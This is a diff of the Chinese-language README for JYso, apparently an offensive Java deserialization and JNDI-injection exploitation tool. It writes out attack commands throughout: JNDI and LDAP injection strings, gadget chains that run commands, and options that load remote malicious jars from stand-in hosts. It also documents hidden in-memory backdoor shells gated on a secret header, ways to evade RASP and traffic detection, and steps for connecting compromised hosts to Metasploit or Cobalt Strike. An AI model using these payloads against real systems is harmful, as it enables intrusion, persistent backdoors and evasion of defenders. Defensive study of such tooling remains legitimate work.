@@ -1,8 +1,8 @@
-# 1 JNDI
+# JNDI
 
 **Gadget不区分大小写**
 
-## 1.1 JNDI路由
+## JNDI路由
 
 - 支持引用远程类加载方式打入（Basic路由）
     - Oracle JDK 11.0.1, 8u191, 7u201, and 6u211及以后的版本，为了限制LDAP协议的JNDI利用，将系统属性com.sun.jndi.ldap.object.trustURLCodebase的默认值设置为false，即默认不允许LDAP从远程地址加载objectfactory类
@@ -22,7 +22,7 @@
         - com.alibaba.druid.pool.DruidDataSourceFactory
         - org.apache.tomcat.jdbc.pool.DataSourceFactory
 
-## 1.2 JNDI启动参数
+## JNDI启动参数
 
 使用 ```java -jar JYso-[version].jar -j -h``` 查看参数说明，其中 ```--ip``` 参数为必选参数
 
@@ -42,7 +42,7 @@ Usage: java -jar JYso-[version].jar -j [options]
     -j   --jndi     start JNDImode
 ```
 
-## 1.3 JNDI启动
+## JNDI启动
 
 + 一般启动示例
 ```
@@ -158,7 +158,7 @@ http://127.0.0.1:3456/setRoute?a=Deserialization/CommonsCollections6/command/Bas
 
 ![](https://gallery-1304405887.cos.ap-nanjing.myqcloud.com/markdown%E5%BE%AE%E4%BF%A1%E6%88%AA%E5%9B%BE_20230706103914.png)
 
-# 2 Echo使用
+# Echo使用
 
 - 命令 `EX-AllEcho`：DFS 找 Request 命令执行回显
 - 命令 `EX-TomcatEcho`：Tomcat 命令执行回显
@@ -207,7 +207,7 @@ ldap://127.0.0.1:1389/TomcatBypass/E-Meterpreter/msf/[msf_ip]/[msf_port]
 
 ---
 
-# 3 内存马
+# 内存马
 
 解决 Shiro Header 头部过长问题：
 
@@ -283,7 +283,7 @@ rmi://127.0.0.1/E-MemShellClass
 java -jar JYso-[version].jar -y -g [Gadget] -p "[EX-MemShellClass]" 
 ```
 
-## 3.1 命令执行及后门类
+## 命令执行及后门类
 
 对于植入的内存马及恶意逻辑，首先为了隐藏内存马，通过逻辑进行了判断，需要在请求 Header 中添加 `Referer: https://QI4L.cn/ `，其次执行不同的逻辑：
 这个校验的 header 头部和值可以通过 `-hk "Referer" -hv "https://QI4L.cn/"` 来进行自定义指定。
@@ -306,7 +306,7 @@ java -jar JYso-[version].jar -y -g [Gadget] -p "[EX-MemShellClass]"
 
 7. 如果是  **Tomcat Upgrade**  内存马，需要指定 `Connection: Upgrade` 以及 `Upgrade: version.txt`，程序会从 Header 中的 `X-Token-Data` 中读取待执行的命令，并将结果放回 response 中回显，可以使用 `-u "/aaa" -ch "testecho"` 来指定。
 
-## 1.3.2 RMI 内存马
+## RMI 内存马
 
 对于 RMIBindTemplate
 是在目标服务器上的指定端口启动注册中心（如果没有），并向其中绑定恶意的后门类，配合 `exploit.org.qi.ysuserial.RMIBindExploit`
@@ -340,7 +340,7 @@ java -jar JYso-[version].jar -y -g [Gadget] -p "[EX-MemShellClass]"
 
 ---
 
-# 1.4 SignedObject 二次反序列化 Gadget
+# SignedObject 二次反序列化 Gadget
 
 用来进行某些场景的绕过（常见如 TemplatesImpl 黑名单，CTF 中常出现的 CC 无数组加黑名单等）
 
@@ -374,7 +374,7 @@ java -jar JYso-[version].jar -y -g [Gadget] -p "CC:CommonsCollections6:b3BlbiAtY
 
 ---
 
-# 1.5 Gadget
+# Gadget
 
 ```text7
 [root]#~  Usage: java -jar JYso-[version].jar -y -g [payload] -p [command] [options]
@@ -493,12 +493,12 @@ If you want your payload being extremely short，you could just use:
 java -jar JYso-[version].jar -y -g [payload] -p '[command]' -i -f evil.ser
 ```
 
-## 1.5.1 针对 TemplatesImpl
+## 针对 TemplatesImpl
 
 原版仅使用了 Runtime 的命令执行方式，这里对其进行深度的扩展，并植入了多种内存马的功能。
 
 
-## 1.5.2 针对 ChainedTransformer
+## 针对 ChainedTransformer
 
 - CommonsCollections1
 - CommonsCollections5
@@ -512,18 +512,46 @@ java -jar JYso-[version].jar -y -g [payload] -p '[command]' -i -f evil.ser
 本项目为其拓展了除了 Runtime 执行命令意外的多种利用方式，具体如下：
 
 - TS ：Thread Sleep - 通过 `Thread.sleep()` 的方式来检查是否存在反序列化漏洞，使用命令：`TS-10`
+
+[![asciicast](https://asciinema.org/a/q4VmDGKKIhCtdt1kTidULQ3vf.svg)](https://asciinema.org/a/q4VmDGKKIhCtdt1kTidULQ3vf)
+
 - RC ：Remote Call - 通过 `URLClassLoader.loadClass()` 来调用远程恶意类并初始化，使用命令：`RC-http://xxxx.com/evil.jar#EvilClass`
+
+[![asciicast](https://asciinema.org/a/LW3fCFfaN4qVEbWQDEUlEPxis.svg)](https://asciinema.org/a/LW3fCFfaN4qVEbWQDEUlEPxis)
+
 - WF ：Write File - 通过 `FileOutputStream.write()` 来写入文件，使用命令：`WF-/tmp/shell#d2hvYW1p`
+
+[![asciicast](https://asciinema.org/a/lxp3cNBxNqbsL7LdzLD8Ydjfw.svg)](https://asciinema.org/a/lxp3cNBxNqbsL7LdzLD8Ydjfw)
+
 - PB ：ProcessBuilder 通过 `ProcessBuilder.start()` 来执行系统命令，使用命令 `PB-lin-d2hvYW1p` / `PB-win-d2hvYW1p`分别在不同操作系统执行命令
+
+[![asciicast](https://asciinema.org/a/yppaIpNnw4Qz3VShnpOkZVlda.svg)](https://asciinema.org/a/yppaIpNnw4Qz3VShnpOkZVlda)
+
 - SE ：ScriptEngine - 通过 `ScriptEngineManager.getEngineByName('js').eval()` 来解析 JS 代码调用 Runtime 执行命令，使用命令 `SE-d2hvYW1`
+
+[![asciicast](https://asciinema.org/a/0KwfU5ohj5CK55pKVb99dqykq.svg)](https://asciinema.org/a/0KwfU5ohj5CK55pKVb99dqykq)
+
 - DL ：DNS LOG - 通过 `InetAddress.getAllByName()` 来触发 DNS 解析，使用命令 `DL-xxxdnslog.cn`
+
+[![asciicast](https://asciinema.org/a/lqCannTUPB72JoXgcypO9VIe0.svg)](https://asciinema.org/a/lqCannTUPB72JoXgcypO9VIe0)
+
 - HL ：HTTP LOG - 通过 `URL.getContent()` 来触发 HTTP LOG，使用命令 `HL-http://xxx.com`
+
+[![asciicast](https://asciinema.org/a/cnrUXCZKRD32RaiHeq7ezIvFu.svg)](https://asciinema.org/a/cnrUXCZKRD32RaiHeq7ezIvFu)
+
 - BC ：BCEL Classloader - 通过 `..bcel...ClassLoader.loadClass().newInstance()` 来加载 BCEL 类字节码，使用命令 `BC-$BCEL$xxx`，也可以使用 `BC-EX-TomcatEcho` 或 `BC-LF-/tmp/aaa.class` 来执行高级功能
+
+[![asciicast](https://asciinema.org/a/cnrUXCZKRD32RaiHeq7ezIvFu.svg)](https://asciinema.org/a/cnrUXCZKRD32RaiHeq7ezIvFu)
+
 - JD ：JNDI Lookup - 通过 `InitialContext.lookup()` 来触发 JNDI 注入，使用命令 `JD-ldap://xxx/xx`
+
+[![asciicast](https://asciinema.org/a/MnWeVV3UAk84qJjXFe8sGSfJo.svg)](https://asciinema.org/a/MnWeVV3UAk84qJjXFe8sGSfJo)
+
 - 其他：普通命令执行 - 通过 `Runtime.getRuntime().exec()` 执行系统命令，使用命令 `whoami`
 
-这里需要注意的是，使用 PB 执行系统命令、WF 写入文件的内容、SE 执行命令时，为了防止传参错误，需要<font color="purple">对传入的命令使用
-base64 编码</font>。
+[![asciicast](https://asciinema.org/a/4McfU8mAzrzYTGz79BoyWcBT2.svg)](https://asciinema.org/a/4McfU8mAzrzYTGz79BoyWcBT2)
+
+这里需要注意的是，使用 PB 执行系统命令、WF 写入文件的内容、SE 执行命令时，为了防止传参错误，需要 **对传入的命令使用 base64 编码**
 
 除了上面的利用，项目也通过 ScriptEngineManager 执行 JS 的方式支持了 `EX-` 的写法，也就是说针对 ChainedTransformer 利用方式也可以打入内存马或回显。
 
@@ -573,7 +601,7 @@ java -jar JYso-[version].jar -y -g CommonsCollections1 -p 'open -a Calculator.ap
 
 > 更多使用可以看链子对应代码处的具体注释。
 
-# 1.6 任意自定义代码
+# 任意自定义代码
 
 如果你不想使用本项目中提供的恶意逻辑，也不想执行命令，可以通过自定义代码的形式，自定义代码将会在目标服务器通过 ClassLoader
 并使用了字节码缩短技术，减少Payload体积
@@ -588,7 +616,7 @@ java -jar JYso-[version].jar -y -g CommonsCollections3 -p LF-/tmp/evil.class
 
 
 
-# 1.7 URLDNS 探测目标类
+# URLDNS 探测目标类
 
 为了解决有反序列化利用点但是无链可用的状态，本项目提供了基于 URLDNS 探测目标类的功能。这条链会根据目标环境中不同的类是否存在来判断系统环境、依赖版本，主要包含如下表格中的内容：
 
@@ -632,7 +660,7 @@ java -jar JYso-[version].jar -y -g URLDNS -p 'all:xxx.dns.log'
 ldap://127.0.0.1:1389/Deserialization/URLDNS/command/Base64/[base64_encoded_all:xxxxxx.dns.log])
 ```
 
-# 1.8 其他利用链的拓展
+# 其他利用链的拓展
 
 对于 BeanShell1 及 Clojure 这两个基于脚本语言解析的漏利用方式。
 
@@ -647,7 +675,7 @@ ldap://127.0.0.1:1389/Deserialization/URLDNS/command/Base64/[base64_encoded_all:
 
 对于 BeanShell1，还通过 ScriptEngineManager 执行 JS 的方式支持回显或内存马的打入。使用方式同上：`EX-`
 
-# 1.9 流量层面
+# 流量层面
 
 对于冰蝎和哥斯拉，他们自己在流量和Java层都有很多可以提取的特征，这里没有办法去管控，需要各位自行去魔改，其实也并不难。本项目把一些大家实现的比较类似的一些特征进行了去除。
 
@@ -672,14 +700,14 @@ java -jar JYso-[version].jar -y -g CommonsBeanutils1 -p 'EX-MS-TEXMSFromThread' 
 
 
 
-# 2.0 RASP 层面
+# RASP 层面
 
 对于漏洞执行常使用的 Runtime、URLClassLoader 等，很多 RASP 都进行了 Hook，在攻击时可能会被拦截，这里我使用了一些反射调用 native 方法之类的技术去尝试 RASP
 的防御，具体的技术实现就不细说了，感兴趣的朋友可以反编译 jar 包查看相关代码。 可以使用 -o 参数指定使用绕过 RASP 的相关技术。
 
 目前已支持动态生成混淆的类名，不存在任何 `qi4l` 关键字。
 
-# 2.1 Exploit
+# Exploit
 
 除了单独的参数外，其余参数与 payload 的参数保持一致
 
@@ -698,7 +726,7 @@ java -jar JYso-[version].jar -y -g CommonsBeanutils1 -p 'EX-MS-TEXMSFromThread' 
 java -cp JYso-[version].jar -y com.qi4l.jndi.exploit.JRMPListener 8888 -g CommonsCollections1 -p whoami
 ```
 
-# 2.2 普通命令执行
+# 普通命令执行
 
 + JNDI-Injection-Exploit 用法：
 ```
@@ -710,6 +738,6 @@ ${jndi:ldap://127.0.0.1:1389/[Basic or TomcatBypass ]/command/base64/[base64cmd]
 java -jar JYso-[version].jar -y -g [Gadget] -p "calc" 
 ```
 
-# 2.3 MSF/CS 上线
+# MSF/CS 上线
 
 使用 MSF 的上线载荷配合远程 Jar 包调用完成 MSF 上线，后续可转 CS。
